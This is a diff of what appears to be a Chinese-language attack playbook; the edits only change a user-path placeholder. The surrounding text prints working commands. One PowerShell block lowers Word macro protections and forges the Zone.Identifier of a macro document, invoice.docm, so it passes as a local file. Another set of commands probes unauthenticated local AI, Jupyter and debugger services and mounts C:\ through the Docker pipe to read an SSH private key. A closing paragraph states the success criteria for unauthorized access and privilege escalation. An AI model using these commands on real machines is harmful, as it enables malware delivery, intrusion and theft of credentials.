@@ -242,7 +242,7 @@ Set-Content "C:\Program Files\Mozilla Firefox\distribution\policies.json" -Encod
 ```powershell
 $w="HKCU:\Software\Microsoft\Office\16.0\Word\Security"; New-Item $w -Force | Out-Null
 Set-ItemProperty $w VBAWarnings 1; Set-ItemProperty $w AccessVBOM 1; Set-ItemProperty $w DisableAllApplicationAddins 0
-$loc="$w\Trusted Locations\LOC1"; New-Item $loc -Force | Out-Null; Set-ItemProperty $loc Path "C:\Users\<USER>\Documents\"; Set-ItemProperty $loc AllowSubfolders 1 -Type DWord
+$loc="$w\Trusted Locations\LOC1"; New-Item $loc -Force | Out-Null; Set-ItemProperty $loc Path "C:\Users\[user]\Documents\"; Set-ItemProperty $loc AllowSubfolders 1 -Type DWord
 Unblock-File .\invoice.docm; Remove-Item -Stream Zone.Identifier .\invoice.docm -ErrorAction SilentlyContinue
 Set-Content -Stream Zone.Identifier -Value "[ZoneTransfer]`r`nZoneId=0" .\invoice.docm   # 伪造成本地文件
 ```
@@ -512,7 +512,7 @@ curl -s http://127.0.0.1:11434/api/tags; curl -s http://127.0.0.1:1234/v1/models
 curl -s "http://127.0.0.1:8888/api/contents?token=" | head -c 400
 curl -s http://127.0.0.1:9229/json/list | jq -r '.[].webSocketDebuggerUrl'    # Node inspector；JDWP 用 jdb -attach 127.0.0.1:5005
 export DOCKER_HOST="npipe:////./pipe/docker_engine"; docker version            # PowerShell: $env:DOCKER_HOST="npipe:////./pipe/docker_engine"
-docker run --rm -v C:\:/h alpine chroot /h cmd /c "whoami & type C:\Users\<USER>\.ssh\id_rsa"
+docker run --rm -v C:\:/h alpine chroot /h cmd /c "whoami & type C:\Users\[user]\.ssh\id_rsa"
 ```
 **判据**：无 token 返回 200 且含数据（`/api/tags` 列出模型、`/api/contents` 列出目录）= 未授权；`docker version` 回包含 `Server` 段 = 管道可用，挂 `C:\` 后读到任意文件即提权成立；CDP 的 `Runtime.evaluate` 回包无 `exceptionDetails` = 代码已在客户端进程内跑（脚本见 §3）。
 
